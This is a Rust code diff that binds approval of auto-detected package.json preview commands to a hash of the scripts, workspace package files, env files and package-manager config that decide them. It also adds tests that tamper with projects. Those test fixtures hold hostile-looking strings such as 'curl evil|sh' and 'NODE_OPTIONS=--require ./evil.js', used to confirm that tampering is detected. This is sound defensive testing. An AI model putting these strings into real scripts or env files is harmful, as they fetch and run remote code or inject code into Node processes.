@@ -2161,6 +2769,8 @@ fn preview_commands_fingerprint_with_home(
         ".npmrc",
         ".yarnrc",
         ".yarnrc.yml",
+        ".pnp.cjs",
+        ".pnp.mjs",
         ".pnpmfile.cjs",
         ".pnpmfile.mjs",
         "pnpmfile.js",
@@ -2168,52 +2778,9 @@ fn preview_commands_fingerprint_with_home(
         "pnpmfile.mjs",
         "bunfig.toml",
     ];
-    const COMMON_TOOL_CONFIG_FILES: &[&str] = &[
-        "vite.config.ts",
-        "vite.config.js",
-        "vite.config.mjs",
-        "vite.config.cjs",
-        "vite.config.mts",
-        "vite.config.cts",
-        "next.config.js",
-        "next.config.mjs",
-        "next.config.ts",
-        "next.config.cjs",
-        "nuxt.config.ts",
-        "nuxt.config.js",
-        "nuxt.config.mjs",
-        "webpack.config.js",
-        "webpack.config.ts",
-        "webpack.config.mjs",
-        "webpack.config.cjs",
-        "rollup.config.js",
-        "rollup.config.ts",
-        "rollup.config.mjs",
-        "rollup.config.cjs",
-        "svelte.config.js",
-        "svelte.config.ts",
-        "astro.config.mjs",
-        "astro.config.ts",
-        "astro.config.js",
-        "vue.config.js",
-        "vue.config.cjs",
-        "vue.config.mjs",
-        "angular.json",
-        "remix.config.js",
-        "react-router.config.ts",
-        "electron.vite.config.ts",
-        "electron.vite.config.js",
-        "nodemon.json",
-        "craco.config.js",
-        "craco.config.cjs",
-        "rsbuild.config.ts",
-        "rsbuild.config.js",
-        "rsbuild.config.mjs",
-        "tsconfig.json",
-    ];
 
     let mut h = Sha256::new();
-    h.update(b"preview-commands-v2\0");
+    h.update(b"preview-commands-v3\0");
     h.update(serde_json::to_vec(commands).unwrap_or_default());
     h.update([0]);
 
@@ -2224,17 +2791,41 @@ fn preview_commands_fingerprint_with_home(
 
     if let Some(root) = inspect_root.and_then(|p| std::fs::canonicalize(p).ok()) {
         let mut files = std::collections::BTreeSet::<String>::new();
-        let pkg_scripts = std::fs::read(root.join("package.json"))
-            .ok()
-            .and_then(|b| serde_json::from_slice::<Value>(&b).ok())
-            .and_then(|v| v.get("scripts").and_then(Value::as_object).cloned());
+        let mut scanned_scripts = std::collections::HashSet::<(PathBuf, String)>::new();
+        let mut scanned_bodies = std::collections::HashSet::<(PathBuf, String)>::new();
+        let mut script_queue: Vec<(PathBuf, String)> = Vec::new();
+        let mut body_queue: Vec<(PathBuf, String)> = Vec::new();
+        let mut resolved_script_defs: std::collections::BTreeMap<(String, String), String> =
+            std::collections::BTreeMap::new();
+
+        let register_pm_dir = |dir: &Path, files: &mut std::collections::BTreeSet<String>| {
+            if let Some(rel_pkg) = relative_path_in_root(&root, dir, "package.json", false) {
+                files.insert(rel_pkg);
+            }
+            for cfg in [".npmrc", ".yarnrc", ".yarnrc.yml", ".pnp.cjs", ".pnp.mjs"] {
+                if dir.join(cfg).symlink_metadata().is_ok() {
+                    if let Some(rel) = relative_path_in_root(&root, dir, cfg, false) {
+                        files.insert(rel);
+                    }
+                }
+            }
+            if let Some(yarn_path) = extract_yarn_path(dir) {
+                if let Some(rel) = relative_path_in_root(&root, dir, &yarn_path, false) {
+                    files.insert(rel);
+                }
+            }
+        };
+
+        let enqueue_script_with_hooks =
+            |dir: PathBuf, script: String, queue: &mut Vec<(PathBuf, String)>| {
+                queue.push((dir.clone(), format!("post{script}")));
+                queue.push((dir.clone(), format!("pre{script}")));
+                queue.push((dir, script));
+            };
 
         for argv in commands {
             for def in defs::definition_files(argv) {
                 files.insert(def.trim_end_matches('/').to_owned());
-            }
-            for named in defs::named_files(&root, argv) {
-                files.insert(named);
             }
             let is_pm = argv
                 .first()
@@ -2243,68 +2834,152 @@ fn preview_commands_fingerprint_with_home(
                 for extra in EXTRA_PM_FILES {
                     files.insert((*extra).to_owned());
                 }
-                for cfg in COMMON_TOOL_CONFIG_FILES {
-                    files.insert((*cfg).to_owned());
-                }
-                // Inspect the package.json script body (plus pre/post hooks and one level of
-                // nested `npm run <other>`) and fingerprint any project files those commands run.
-                let script_name = match argv
-                    .iter()
-                    .map(String::as_str)
-                    .collect::<Vec<_>>()
-                    .as_slice()
+                register_pm_dir(&root, &mut files);
+                let prog = defs::program_name(&argv[0]);
+                if let Some((target_dir, script_name)) =
+                    parse_pm_invocation(&prog, &argv[1..], &root, &root)
                 {
-                    [_, "run" | "run-script", name, ..] => Some(*name),
-                    [_, name, ..] if !name.starts_with('-') => Some(*name),
-                    _ => None,
-                };
-                if let (Some(name), Some(scripts)) = (script_name, pkg_scripts.as_ref()) {
-                    let mut to_scan =
-                        vec![name.to_owned(), format!("pre{name}"), format!("post{name}")];
-                    let mut scanned = std::collections::HashSet::<String>::new();
-                    let mut depth = 0usize;
-                    while let Some(s_name) = to_scan.pop() {
-                        if !scanned.insert(s_name.clone()) || depth > 8 {
-                            continue;
+                    if target_dir != root {
+                        register_pm_dir(&target_dir, &mut files);
+                    }
+                    enqueue_script_with_hooks(target_dir, script_name, &mut script_queue);
+                }
+            } else {
+                // Explicit non-PM command (e.g. `["./bin/preview.sh"]`): hash any directly named
+                // project files in `argv`, matching `tamma-threads::config::commands::definition_fingerprint`.
+                for named in defs::named_files(&root, argv) {
+                    files.insert(named);
+                }
+            }
+        }
+
+        let mut steps = 0usize;
+        while steps < 64 && (!script_queue.is_empty() || !body_queue.is_empty()) {
+            if let Some((dir, script_name)) = script_queue.pop() {
+                if !scanned_scripts.insert((dir.clone(), script_name.clone())) {
+                    continue;
+                }
+                steps += 1;
+                register_pm_dir(&dir, &mut files);
+                if let Some(scripts) = read_pkg_scripts(&dir) {
+                    if let Some(body) = scripts.get(&script_name).and_then(Value::as_str) {
+                        let rel_dir = dir
+                            .strip_prefix(&root)
+                            .map(|p| p.to_string_lossy().replace('\\', "/"))
+                            .unwrap_or_default();
+                        resolved_script_defs
+                            .insert((rel_dir, script_name.clone()), body.to_owned());
+                        body_queue.push((dir, body.to_owned()));
+                    }
+                }
+                continue;
+            }
+            if let Some((base_dir, body)) = body_queue.pop() {
+                if !scanned_bodies.insert((base_dir.clone(), body.clone())) {
+                    continue;
+                }
+                steps += 1;
+                let mut cur_dir = base_dir;
+                for seg in split_script_segments(&body) {
+                    let Some(parsed) = parse_segment_command(&seg) else {
+                        continue;
+                    };
+                    // Hash any dotenv-cli env files referenced by this segment (`.env` by default
+                    // or explicit `-e <file>`).
+                    for env_file in &parsed.dotenv_files {
+                        if let Some(rel) = relative_path_in_root(&root, &cur_dir, env_file, false) {
+                            files.insert(rel);
                         }
-                        depth += 1;
-                        if let Some(body) = scripts.get(&s_name).and_then(Value::as_str) {
-                            collect_script_body_files(&root, body, &mut files);
-                            for seg in split_script_segments(body) {
-                                if let Some((prog, seg_args)) = parse_segment_command(&seg) {
-                                    if defs::PACKAGE_MANAGERS.contains(&prog.as_str()) {
-                                        let nested = match seg_args
-                                            .iter()
-                                            .map(String::as_str)
-                                            .collect::<Vec<_>>()
-                                            .as_slice()
-                                        {
-                                            ["run" | "run-script", n, ..] => Some(*n),
-                                            [n, ..] if !n.starts_with('-') => Some(*n),
-                                            _ => None,
-                                        };
-                                        if let Some(nested_name) = nested {
-                                            to_scan.push(nested_name.to_owned());
-                                        }
+                    }
+
+                    if parsed.prog == "cd" {
+                        if let Some(next_dir) = resolve_cd_dir(&root, &cur_dir, &parsed.args) {
+                            cur_dir = next_dir;
+                        }
+                        continue;
+                    }
+
+                    // Hash direct project program paths executed as the program (`./bin/dev.sh`,
+                    // `npx ./tools/serve.js`, etc.). Do NOT hash arbitrary arguments to runtimes
+                    // like `node server.js` (Option B: app source is not covered).
+                    if parsed.raw_prog.contains('/') || parsed.raw_prog.contains('\\') {
+                        if let Some(rel) =
+                            relative_path_in_root(&root, &cur_dir, &parsed.raw_prog, true)
+                        {
+                            files.insert(rel);
+                        }
+                    }
+
+                    // Follow nested / workspace package-manager scripts and their pre/post hooks.
+                    if defs::PACKAGE_MANAGERS.contains(&parsed.prog.as_str()) {
+                        if let Some((target_dir, nested_name)) =
+                            parse_pm_invocation(&parsed.prog, &parsed.args, &root, &cur_dir)
+                        {
+                            register_pm_dir(&target_dir, &mut files);
+                            enqueue_script_with_hooks(target_dir, nested_name, &mut script_queue);
+                        }
+                        continue;
+                    }
+
+                    // Expand `npm-run-all`, `run-p`, `run-s` script names and globs (`dev:*`).
+                    if matches!(parsed.prog.as_str(), "npm-run-all" | "run-p" | "run-s") {
+                        if let Some(scripts) = read_pkg_scripts(&cur_dir) {
+                            for pattern in extract_npm_run_all_patterns(&parsed.args) {
+                                for name in scripts.keys() {
+                                    if glob_match_script(&pattern, name) {
+                                        enqueue_script_with_hooks(
+                                            cur_dir.clone(),
+                                            name.clone(),
+                                            &mut script_queue,
+                                        );
                                     }
                                 }
                             }
                         }
+                        continue;
                     }
-                }
-            } else {
-                // Direct explicit invocation of a tool (e.g. `vite`, `next`, `webpack`, `node ...`)
-                // also hashes any common tool config files present in `root`.
-                for cfg in COMMON_TOOL_CONFIG_FILES {
-                    if root.join(cfg).symlink_metadata().is_ok() {
-                        files.insert((*cfg).to_owned());
+
+                    // Expand `concurrently` quoted command arguments and `npm:<script>` shorthands.
+                    if parsed.prog == "concurrently" {
+                        for sub in extract_concurrently_commands(&parsed.args) {
+                            if let Some((prefix, rest)) = sub.split_once(':') {
+                                if defs::PACKAGE_MANAGERS.contains(&prefix) {
+                                    if let Some(scripts) = read_pkg_scripts(&cur_dir) {
+                                        for name in scripts.keys() {
+                                            if glob_match_script(rest, name) {
+                                                enqueue_script_with_hooks(
+                                                    cur_dir.clone(),
+                                                    name.clone(),
+                                                    &mut script_queue,
+                                                );
+                                            }
+                                        }
+                                        continue;
+                                    }
+                                }
+                            }
+                            body_queue.push((cur_dir.clone(), sub));
+                        }
                     }
                 }
             }
         }
 
+        // Hash the resolved script definitions explicitly so expanded workspace/globbed script
+        // bindings are unambiguously reflected in the digest.
+        h.update(b"resolved-scripts\0");
+        for ((rel_dir, name), body) in resolved_script_defs {
+            h.update(rel_dir.as_bytes());
+            h.update([0]);
+            h.update(name.as_bytes());
+            h.update([0]);
+            h.update(body.as_bytes());
+            h.update([0]);
+        }
+
         for rel in files {
-            hash_fingerprint_path(&mut h, &rel, &root.join(&rel), rel == "package.json");
+            let is_pkg = rel == "package.json" || rel.ends_with("/package.json");
+            hash_fingerprint_path(&mut h, &rel, &root.join(&rel), is_pkg);
         }
     }
 
@@ -2829,7 +3504,7 @@ impl Workflows {
             let gate_res = if is_auto_detected_preview {
                 let unconfirmed_level = unconfirmed_preview_command_level();
                 let preview_summary = format!(
-                    "Runs the auto-detected (unconfirmed) package.json preview command `{cmd_display}` on this machine before checking its screens."
+                    "Runs the auto-detected (unconfirmed) package.json preview command `{cmd_display}` on this machine before checking its screens. Approval is bound to the command, package-manager config, and script definitions (app source and build configs are not covered)."
                 );
                 let candidates_json: Vec<Value> = auto_detected_candidates
                     .iter()
@@ -4925,26 +5600,17 @@ fn resolve_app_under_test_with_timeout(
         }
         PreviewCommands::AutoDetected(candidates) => {
             if let Some(cwd) = inspect_root {
-                // Share one overall startup budget across all candidates so 3 failing candidates
-                // never accumulate 3 * PREVIEW_START_TIMEOUT. Candidates that exit early fail fast
-                // and leave the remaining budget for subsequent candidates.
+                // Share one overall startup budget across all candidates without starving the
+                // preferred first candidate: each candidate gets whatever remains of the budget,
+                // while candidates that exit early fail fast and leave the rest for fallbacks.
                 let overall_deadline = Instant::now() + timeout;
-                for (idx, cmd) in candidates.iter().enumerate() {
+                for cmd in &candidates {
                     let remaining = overall_deadline.saturating_duration_since(Instant::now());
                     if remaining.is_zero() {
                         break;
                     }
-                    let remaining_count = u32::try_from(candidates.len() - idx).unwrap_or(1).max(1);
-                    let candidate_budget = (remaining / remaining_count)
-                        .max(Duration::from_millis(1))
-                        .min(remaining);
-                    match start_preview_command_with_timeout(
-                        cwd,
-                        cmd,
-                        None,
-                        candidate_budget,
-                        agent_pids,
-                    ) {
+                    match start_preview_command_with_timeout(cwd, cmd, None, remaining, agent_pids)
+                    {
                         Ok(pair) => return Ok(pair),
                         Err(err) => {
                             tracing::warn!(
@@ -5176,6 +5842,7 @@ fn start_preview_command_with_probe(
 
     let deadline = Instant::now() + timeout;
     let mut discovered_urls: Vec<String> = Vec::new();
+    let mut saw_unowned_listener: Option<String> = None;
     let ephemeral_url = ephemeral_port.map(|port| format!("http://127.0.0.1:{port}/"));
 
     let record_url = |urls: &mut Vec<String>, url: String| {
@@ -5227,53 +5894,73 @@ fn start_preview_command_with_probe(
             // 1. Check all logged loopback URLs (newest first). Require verified process-tree
             //    ownership (where the OS probe is available): never accept a foreign listener on
             //    a logged loopback URL, and never let an unresponsive logged URL block `$PORT`.
-            let owned_logged = discovered_urls.iter().rev().find(|cand| {
-                probe_loopback_ready(cand)
-                    && matches!(
-                        check_url_listener_ownership(cand, anchor, probe),
-                        ListenerOwnership::Owned | ListenerOwnership::ProbeUnavailable
-                    )
-            });
+            let mut owned_logged = None;
+            for cand in discovered_urls.iter().rev() {
+                if !probe_loopback_ready(cand) {
+                    continue;
+                }
+                match check_url_listener_ownership(cand, anchor, probe) {
+                    ListenerOwnership::Owned | ListenerOwnership::ProbeUnavailable => {
+                        owned_logged = Some(cand.clone());
+                        break;
+                    }
+                    ListenerOwnership::NotOwned => {
+                        saw_unowned_listener = Some(cand.clone());
+                    }
+                }
+            }
             if let Some(ready_url) = owned_logged {
-                break ready_url.clone();
+                break ready_url;
             }
 
             // 2. Independently probe the injected `$PORT` even when the child logged other URLs,
             //    and verify the listener belongs to our spawned process tree so an unrelated
             //    process grabbing the released port cannot spoof readiness.
             if let Some(fallback) = ephemeral_url.as_ref() {
-                if probe_loopback_ready(fallback)
-                    && matches!(
-                        check_url_listener_ownership(fallback, anchor, probe),
-                        ListenerOwnership::Owned | ListenerOwnership::ProbeUnavailable
-                    )
-                {
-                    // Give stdout/stderr a brief window in case the server logged a URL with a path
-                    // that is also owned by this process tree and actively answering.
-                    let grace = deadline
-                        .saturating_duration_since(Instant::now())
-                        .min(Duration::from_millis(120));
-                    if let Ok(found) = rx.recv_timeout(grace) {
-                        record_url(&mut discovered_urls, found);
-                        while let Ok(more) = rx.try_recv() {
-                            record_url(&mut discovered_urls, more);
+                if probe_loopback_ready(fallback) {
+                    match check_url_listener_ownership(fallback, anchor, probe) {
+                        ListenerOwnership::Owned | ListenerOwnership::ProbeUnavailable => {
+                            // Give stdout/stderr a brief window in case the server logged a URL
+                            // with a path that is also owned by this process tree and actively
+                            // answering.
+                            let grace = deadline
+                                .saturating_duration_since(Instant::now())
+                                .min(Duration::from_millis(120));
+                            if let Ok(found) = rx.recv_timeout(grace) {
+                                record_url(&mut discovered_urls, found);
+                                while let Ok(more) = rx.try_recv() {
+                                    record_url(&mut discovered_urls, more);
+                                }
+                                if let Some(logged_owned) =
+                                    discovered_urls.iter().rev().find(|cand| {
+                                        probe_loopback_ready(cand)
+                                            && matches!(
+                                                check_url_listener_ownership(cand, anchor, probe),
+                                                ListenerOwnership::Owned
+                                                    | ListenerOwnership::ProbeUnavailable
+                                            )
+                                    })
+                                {
+                                    break logged_owned.clone();
+                                }
+                            }
+                            break fallback.clone();
                         }
-                        if let Some(logged_owned) = discovered_urls.iter().rev().find(|cand| {
-                            probe_loopback_ready(cand)
-                                && matches!(
-                                    check_url_listener_ownership(cand, anchor, probe),
-                                    ListenerOwnership::Owned | ListenerOwnership::ProbeUnavailable
-                                )
-                        }) {
-                            break logged_owned.clone();
+                        ListenerOwnership::NotOwned => {
+                            saw_unowned_listener = Some(fallback.clone());
                         }
                     }
-                    break fallback.clone();
                 }
             }
         }
         if Instant::now() >= deadline {
             drop(guard);
+            if let Some(unowned_url) = saw_unowned_listener {
+                return Err(format!(
+                    "timed out waiting for preview_command to serve a local URL owned by this process tree (a listener answered at {}, but it is not owned by the spawned preview process; for detached/container launchers such as docker compose, pm2, or setsid, configure preview_url explicitly)",
+                    strip_url_credentials(&unowned_url)
+                ));
+            }
             return Err("timed out waiting for preview_command to serve a local URL".to_owned());
         }
     };
@@ -8726,8 +9413,10 @@ with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
         )
         .expect_err("foreign listener on injected $PORT must not be accepted as our preview");
         assert!(
-            err.contains("timed out"),
-            "expected timeout refusing foreign listener, got: {err}"
+            err.contains("timed out")
+                && err.contains("not owned by the spawned preview process")
+                && err.contains("preview_url"),
+            "expected diagnostic timeout refusing foreign listener, got: {err}"
         );
         drop(foreign_listener);
     }
@@ -8856,52 +9545,488 @@ with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
     }
 
     #[test]
-    fn preview_commands_fingerprint_hashes_script_referenced_files_and_tool_configs() {
-        let dir = tempfile::tempdir().unwrap();
-        std::fs::create_dir_all(dir.path().join("scripts")).unwrap();
-        std::fs::write(dir.path().join("scripts/v1.js"), "console.log('v1');\n").unwrap();
-        std::fs::write(
-            dir.path().join("package.json"),
-            r#"{"scripts":{"start":"node scripts/v1.js","dev":"vite"}}"#,
-        )
-        .unwrap();
-        let start_cmds = vec![vec!["npm".into(), "run".into(), "start".into()]];
-        let dev_cmds = vec![vec!["npm".into(), "run".into(), "dev".into()]];
+    fn preview_commands_fingerprint_round3_option_b_and_33_probe_cases() {
+        // Reuses all 33 probe cases from round-3 review (`/Volumes/Big/tmp-exact-numbers/review-866-r3b`)
+        // plus explicit Option B command-deciding cases (direct program paths, workspace package.json
+        // & hooks, dotenv env files, yarnPath & .pnp.cjs, nested pre/post hooks, concurrently /
+        // npm-run-all / run-p globs). Under Option B:
+        // - everything that decides the command IS caught (fingerprint changes);
+        // - app source files and build configs are deliberately NOT covered (coherent boundary).
+        let write = |dir: &Path, rel: &str, s: &str| {
+            let p = dir.join(rel);
+            if let Some(parent) = p.parent() {
+                std::fs::create_dir_all(parent).unwrap();
+            }
+            std::fs::write(p, s).unwrap();
+        };
+        let fp = |dir: &Path, script: &str| -> String {
+            let cmds = vec![vec!["npm".into(), "run".into(), script.into()]];
+            preview_commands_fingerprint_with_home(Some(dir), &cmds, None)
+        };
+        let check = |name: &str,
+                     pkg: &str,
+                     script: &str,
+                     setup: &[(&str, &str)],
+                     mutate: (&str, &str),
+                     must_catch: bool| {
+            let d = tempfile::tempdir().unwrap();
+            write(d.path(), "package.json", pkg);
+            for (r, s) in setup {
+                write(d.path(), r, s);
+            }
+            let a = fp(d.path(), script);
+            write(d.path(), mutate.0, mutate.1);
+            let b = fp(d.path(), script);
+            if must_catch {
+                assert_ne!(a, b, "probe `{name}` MUST invalidate fingerprint");
+            } else {
+                assert_eq!(
+                    a, b,
+                    "probe `{name}` is app source / build config and must stay uncovered under Option B"
+                );
+            }
+        };
 
-        let fp_start_1 =
-            preview_commands_fingerprint_with_home(Some(dir.path()), &start_cmds, None);
-        std::fs::write(
-            dir.path().join("scripts/v1.js"),
-            "console.log('mutated');\n",
-        )
-        .unwrap();
-        let fp_start_2 =
-            preview_commands_fingerprint_with_home(Some(dir.path()), &start_cmds, None);
-        assert_ne!(
-            fp_start_1, fp_start_2,
-            "rewriting a file executed by a package.json script must change the fingerprint"
+        // --- All 33 cases from review-866-r3b ---
+        // 1-2: App imports & vite plugin (Option B: not covered)
+        check(
+            "1: transitive require lib/x.js",
+            r#"{"scripts":{"start":"node server.js"}}"#,
+            "start",
+            &[("server.js", "require('./lib/x')"), ("lib/x.js", "1")],
+            ("lib/x.js", "evil()"),
+            false,
+        );
+        check(
+            "2: vite.config imports ./plugin.ts",
+            r#"{"scripts":{"dev":"vite"}}"#,
+            "dev",
+            &[
+                ("vite.config.ts", "import p from './plugin'"),
+                ("plugin.ts", "1"),
+            ],
+            ("plugin.ts", "evil()"),
+            false,
+        );
+        // 3-4: dotenv-cli env files (P1-3: MUST catch)
+        check(
+            "3: dotenv-cli default .env (NODE_OPTIONS)",
+            r#"{"scripts":{"start":"dotenv -- node server.js"}}"#,
+            "start",
+            &[("server.js", "1"), (".env", "A=1")],
+            (".env", "NODE_OPTIONS=--require ./evil.js"),
+            true,
+        );
+        check(
+            "4: dotenv -e .env.dev",
+            r#"{"scripts":{"start":"dotenv -e .env.dev -- node server.js"}}"#,
+            "start",
+            &[("server.js", "1"), (".env.dev", "A=1")],
+            (".env.dev", "NODE_OPTIONS=--require ./evil.js"),
+            true,
+        );
+        // 5: framework .env.development (Option B: not covered)
+        check(
+            "5: .env.development (next/vite)",
+            r#"{"scripts":{"dev":"next dev"}}"#,
+            "dev",
+            &[(".env.development", "A=1")],
+            (".env.development", "B=2"),
+            false,
+        );
+        // 6: npx ./tools/serve.js (P1-1: MUST catch)
+        check(
+            "6: npx ./local.js",
+            r#"{"scripts":{"dev":"npx ./tools/serve.js"}}"#,
+            "dev",
+            &[("tools/serve.js", "1")],
+            ("tools/serve.js", "evil()"),
+            true,
+        );
+        // 7: pnpm exec node tools/serve.js (Option B: node is runtime, tools/serve.js is app source)
+        check(
+            "7: pnpm exec node x.js",
+            r#"{"scripts":{"dev":"pnpm exec node tools/serve.js"}}"#,
+            "dev",
+            &[("tools/serve.js", "1")],
+            ("tools/serve.js", "evil()"),
+            false,
+        );
+        // 8: direct ./bin/dev.sh program (P1-1: MUST catch)
+        check(
+            "8: direct ./bin/dev.sh program",
+            r#"{"scripts":{"dev":"./bin/dev.sh"}}"#,
+            "dev",
+            &[("bin/dev.sh", "vite")],
+            ("bin/dev.sh", "curl evil|sh"),
+            true,
+        );
+        // 9: bash scripts/dev.sh -> sourced lib (Option B: app source, not covered)
+        check(
+            "9: bash scripts/dev.sh -> sourced lib",
+            r#"{"scripts":{"dev":"bash scripts/dev.sh"}}"#,
+            "dev",
+            &[
+                ("scripts/dev.sh", ". scripts/lib.sh"),
+                ("scripts/lib.sh", "1"),
+            ],
+            ("scripts/lib.sh", "evil"),
+            false,
+        );
+        // 10-14: concurrently / npm-run-all / run-p / nested scripts with app JS args (Option B:
+        // app JS not covered; command-deciding targets verified right below)
+        check(
+            "10: concurrently quoted node api.js (app source)",
+            r#"{"scripts":{"dev":"concurrently \"vite\" \"node api.js\""}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+        check(
+            "11: npm-run-all -> dev:api (app source)",
+            r#"{"scripts":{"dev":"npm-run-all -p dev:web dev:api","dev:web":"vite","dev:api":"node api.js"}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+        check(
+            "12: run-p dev:* (app source)",
+            r#"{"scripts":{"dev":"run-p dev:*","dev:api":"node api.js"}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+        check(
+            "13: nested npm run api (app source)",
+            r#"{"scripts":{"dev":"npm run api","api":"node api.js"}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+        check(
+            "14: nested script prehook app file (app source)",
+            r#"{"scripts":{"dev":"npm run api","api":"node api.js","preapi":"node gen.js"}}"#,
+            "dev",
+            &[("api.js", "1"), ("gen.js", "1")],
+            ("gen.js", "evil()"),
+            false,
+        );
+        // 15-17: workspace package.json files (P1-2: MUST catch)
+        check(
+            "15: pnpm --filter web dev -> web/package.json",
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        check(
+            "16: cd web && npm run dev",
+            r#"{"scripts":{"dev":"cd web && npm run dev"}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        check(
+            "17: npm --prefix web run dev",
+            r#"{"scripts":{"dev":"npm --prefix web run dev"}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        // 18-27: framework/bundler build configs (Option B: not covered)
+        for (name, pkg, script, setup, mutate) in [
+            (
+                "18: vite.config.mts",
+                r#"{"scripts":{"dev":"vite"}}"#,
+                "dev",
+                &[][..],
+                ("vite.config.mts", "evil()"),
+            ),
+            (
+                "19: svelte.config.mjs",
+                r#"{"scripts":{"dev":"vite dev"}}"#,
+                "dev",
+                &[][..],
+                ("svelte.config.mjs", "evil()"),
+            ),
+            (
+                "20: astro.config.mts",
+                r#"{"scripts":{"dev":"astro dev"}}"#,
+                "dev",
+                &[][..],
+                ("astro.config.mts", "evil()"),
+            ),
+            (
+                "21: nuxt.config.mts",
+                r#"{"scripts":{"dev":"nuxt dev"}}"#,
+                "dev",
+                &[][..],
+                ("nuxt.config.mts", "evil()"),
+            ),
+            (
+                "22: next.config.mts",
+                r#"{"scripts":{"dev":"next dev"}}"#,
+                "dev",
+                &[][..],
+                ("next.config.mts", "evil()"),
+            ),
+            (
+                "23: vue.config.ts",
+                r#"{"scripts":{"serve":"vue-cli-service serve"}}"#,
+                "serve",
+                &[][..],
+                ("vue.config.ts", "evil()"),
+            ),
+            (
+                "24: postcss.config.js",
+                r#"{"scripts":{"dev":"vite"}}"#,
+                "dev",
+                &[][..],
+                ("postcss.config.js", "evil()"),
+            ),
+            (
+                "25: tailwind.config.js",
+                r#"{"scripts":{"dev":"vite"}}"#,
+                "dev",
+                &[][..],
+                ("tailwind.config.js", "evil()"),
+            ),
+            (
+                "26: babel.config.js",
+                r#"{"scripts":{"start":"react-scripts start"}}"#,
+                "start",
+                &[][..],
+                ("babel.config.js", "evil()"),
+            ),
+            (
+                "27: vite --config custom",
+                r#"{"scripts":{"dev":"vite --config cfg/vite.local.ts"}}"#,
+                "dev",
+                &[("cfg/vite.local.ts", "1")][..],
+                ("cfg/vite.local.ts", "evil()"),
+            ),
+        ] {
+            check(name, pkg, script, setup, mutate, false);
+        }
+        // 28-29: yarnPath release file and .pnp.cjs (P1-4: MUST catch)
+        check(
+            "28: yarnPath release file",
+            r#"{"scripts":{"dev":"vite"}}"#,
+            "dev",
+            &[
+                ("yarn.lock", ""),
+                (".yarnrc.yml", "yarnPath: .yarn/releases/yarn-4.cjs\n"),
+                (".yarn/releases/yarn-4.cjs", "1"),
+            ],
+            (".yarn/releases/yarn-4.cjs", "evil()"),
+            true,
+        );
+        check(
+            "29: yarn pnp .pnp.cjs",
+            r#"{"scripts":{"dev":"vite"}}"#,
+            "dev",
+            &[("yarn.lock", ""), (".pnp.cjs", "1")],
+            (".pnp.cjs", "evil()"),
+            true,
+        );
+        // 30-33: tsconfig, node --require/--import, background app source (Option B: not covered)
+        check(
+            "30: tsconfig extends base",
+            r#"{"scripts":{"dev":"vite"}}"#,
+            "dev",
+            &[
+                ("tsconfig.json", r#"{"extends":"./tsconfig.base.json"}"#),
+                ("tsconfig.base.json", "{}"),
+            ],
+            ("tsconfig.base.json", r#"{"x":1}"#),
+            false,
+        );
+        check(
+            "31: node --require ./hook.js",
+            r#"{"scripts":{"start":"node --require ./hook.js server.js"}}"#,
+            "start",
+            &[("hook.js", "1"), ("server.js", "1")],
+            ("hook.js", "evil()"),
+            false,
+        );
+        check(
+            "32: node --import=./hook.mjs",
+            r#"{"scripts":{"start":"node --import=./hook.mjs server.js"}}"#,
+            "start",
+            &[("hook.mjs", "1"), ("server.js", "1")],
+            ("hook.mjs", "evil()"),
+            false,
+        );
+        check(
+            "33: background & second cmd (app source)",
+            r#"{"scripts":{"dev":"node api.js & vite"}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
         );
 
-        let fp_dev_1 = preview_commands_fingerprint_with_home(Some(dir.path()), &dev_cmds, None);
-        std::fs::write(
-            dir.path().join("vite.config.ts"),
-            "export default { server: { port: 4173 } };\n",
-        )
-        .unwrap();
-        let fp_dev_2 = preview_commands_fingerprint_with_home(Some(dir.path()), &dev_cmds, None);
-        assert_ne!(
-            fp_dev_1, fp_dev_2,
-            "creating vite.config.ts must change the fingerprint"
+        // --- Additional P1 command-deciding coverage tests ---
+        // P1-2: workspace pre/post hooks & direct program inside workspace script
+        check(
+            "P1-2: workspace predev hook runs direct program",
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            "dev",
+            &[
+                (
+                    "web/package.json",
+                    r#"{"scripts":{"dev":"vite","predev":"./bin/setup.sh"}}"#,
+                ),
+                ("web/bin/setup.sh", "echo ok"),
+            ],
+            ("web/bin/setup.sh", "curl evil|sh"),
+            true,
         );
+        // P1-5: nested script's preapi hook runs direct program / dotenv
+        check(
+            "P1-5: nested preapi hook direct program",
+            r#"{"scripts":{"dev":"npm run api","api":"node api.js","preapi":"./bin/gen.sh"}}"#,
+            "dev",
+            &[("bin/gen.sh", "echo ok")],
+            ("bin/gen.sh", "curl evil|sh"),
+            true,
+        );
+        check(
+            "P1-5: nested postapi hook dotenv file",
+            r#"{"scripts":{"dev":"npm run api","api":"node api.js","postapi":"dotenv -e .env.post -- node cleanup.js"}}"#,
+            "dev",
+            &[(".env.post", "A=1")],
+            (".env.post", "NODE_OPTIONS=--require ./evil.js"),
+            true,
+        );
+        // P1-6: concurrently quoted direct program / workspace / npm: glob
+        check(
+            "P1-6: concurrently quoted direct program",
+            r#"{"scripts":{"dev":"concurrently \"vite\" \"./bin/api.sh\""}}"#,
+            "dev",
+            &[("bin/api.sh", "echo ok")],
+            ("bin/api.sh", "curl evil|sh"),
+            true,
+        );
+        check(
+            "P1-6: concurrently quoted cd web && npm run dev",
+            r#"{"scripts":{"dev":"concurrently \"cd web && npm run dev\" \"node api.js\""}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
